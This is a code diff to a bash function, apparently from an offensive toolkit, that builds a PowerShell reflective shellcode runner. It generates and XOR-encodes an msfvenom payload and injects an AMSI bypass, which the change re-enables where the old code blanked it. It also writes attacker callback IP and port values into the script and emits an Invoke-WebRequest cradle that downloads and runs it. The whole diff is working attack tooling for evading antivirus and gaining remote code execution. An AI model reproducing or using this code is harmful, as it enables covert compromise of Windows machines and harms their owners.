@@ -171,21 +171,23 @@ get_powershell_in_memory_shell() {
 
 get_powershell_reflection_shellcode() {
 
-    cp $SCRIPTDIR/../ps1/reflection_shellcode_runner.ps1 .    
+    local target_ps_file="reflection_shellcode_runner_${host_ip}_${host_port}.ps1"
+    cp $SCRIPTDIR/../ps1/reflection_shellcode_runner.ps1 "$target_ps_file"
     local payload_format=ps1
     local payload_output="reflected_shellcode.txt"
     generate_msfvenom_payload
     encode_msfvenom_xor_ps1
-    payload=$(cat "$encoded_payload_output")
+    local payload=$(cat "$encoded_payload_output")
     payload=$(escape_sed "$payload")
     cp $SCRIPTDIR/../cs/amsifail-generator.cs .
-    amsifail=$(dotnet run amsifail-generator.cs)
+    local amsifail=$(get_amsi_bypass)
     amsifail=$(escape_sed "$amsifail")
     echo "amsifail: $amsifail"
-    amsifail=""
-    sed -i -E 's/\{amsifail\}/'"$amsifail"'/g' reflection_shellcode_runner.ps1
-    sed -i -E 's/\{payload\}/'"$payload"'/g' reflection_shellcode_runner.ps1
-    output_cmd=$(generate_iwr_cradle "reflection_shellcode_runner.ps1")
+    sed -i -E 's/\{amsifail\}/'"$amsifail"'/g' "$target_ps_file"
+    sed -i -E 's/\{payload\}/'"$payload"'/g' "$target_ps_file"
+    sed -i -E 's/\{http_ip\}/'"$http_ip"'/g' "$target_ps_file"
+    sed -i -E 's/\{http_port\}/'"$http_port"'/g' "$target_ps_file"
+    output_cmd=$(generate_iwr_cradle "$target_ps_file")
     echo "$output_cmd"
 
 }
